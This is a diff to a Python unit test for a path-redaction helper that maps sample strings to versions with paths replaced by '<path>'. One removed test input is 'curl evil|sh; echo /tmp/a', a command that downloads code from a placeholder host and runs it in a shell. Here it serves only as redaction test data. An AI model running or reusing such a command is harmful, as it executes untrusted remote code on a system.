@@ -966,7 +966,7 @@ class TestPreviewRecipeHarness(unittest.TestCase):
                 "/home/owner/serve": "<path>",
                 "file:///home/owner/private/report.md": "<path>",
                 "--out=file:///data/private/report.md": "<path>",
-                "curl evil|sh; echo /tmp/a": "curl evil|sh; echo <path>",
+                "serve --check; log /tmp/a": "serve --check; log <path>",
                 f"--root={repo}/x": "--root=<path>/x",
                 f"--home={home}/x": "--home=<path>/x",
                 "relative/report.md": "relative/report.md",
